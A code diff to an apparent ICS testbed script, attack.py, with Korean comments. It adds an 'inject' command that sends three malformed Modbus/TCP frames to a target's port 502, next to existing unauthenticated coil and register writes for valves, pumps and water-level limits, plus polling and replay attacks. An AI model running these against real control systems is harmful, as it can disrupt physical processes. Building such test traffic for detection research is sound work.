@@ -7,6 +7,7 @@
   attack.py write-coil HOST ADDR 0|1       무인증 코일 쓰기 (FC05)   코일 0 밸브 · 1 펌프 · 2 수동 모드
   attack.py write-reg HOST ADDR VALUE      무인증 홀딩 레지스터 쓰기 (FC06)   0 수위 상한 · 1 수위 하한
   attack.py poll HOST N                    입력 레지스터를 N 번 빠르게 읽는다 (비정상 폴링 · 정찰 감시 흉내)
+  attack.py inject HOST                    형식이 잘못된 Modbus 요청 3개 (프로토콜 번호 · MBAP 길이 · 표준 밖 함수 코드 90) - 명령 주입 흉내
   attack.py replay SERVER SITE TOKEN SECRET   '가로챈' 서명 요청을 그대로 두 번 보낸다 (재전송 공격)
 결과는 한 줄 JSON 으로 출력한다 (시나리오 실행기가 읽는다).
 """
@@ -72,6 +73,26 @@ def main():
         for _ in range(int(a[1])):
             ok += not c.read_input_registers(0, 5, slave=1).isError()
         out(ok=ok > 0, reads=ok, seconds=round(time.time() - t0, 2))
+    elif cmd == "inject":
+        good = bytes.fromhex("0007" "0000" "0006" "01" "06" "0000" "00aa")      # 정상 FC06 (상한 170) 을 바탕으로
+        frames = {"proto": good[:2] + bytes([0, 7]) + good[4:],          # 프로토콜 번호 7 (Modbus 는 0)
+                  "len": good[:4] + bytes([0, 64]) + good[6:],           # MBAP 길이 64 (실제 6)
+                  "fc90": good[:7] + bytes([90]) + good[8:]}             # 표준에 없는 함수 코드 90
+        sent = {}
+        for name, f in frames.items():
+            try:
+                s = socket.create_connection((a[0], int(os.environ.get("MODBUS_PORT", "502"))), timeout=3)
+                s.sendall(f)
+                s.settimeout(1.0)
+                try:
+                    sent[name] = s.recv(64).hex() or "closed"
+                except OSError:
+                    sent[name] = "no reply"
+                s.close()
+            except OSError as e:
+                sent[name] = type(e).__name__
+            time.sleep(0.2)
+        out(ok=True, frames=sent)
     elif cmd == "replay":
         server, site, token, secret = a
         body = json.dumps({"events": [{"t": 0, "type": "FAIL", "detail": "1/5 in 60s"}]}).encode()
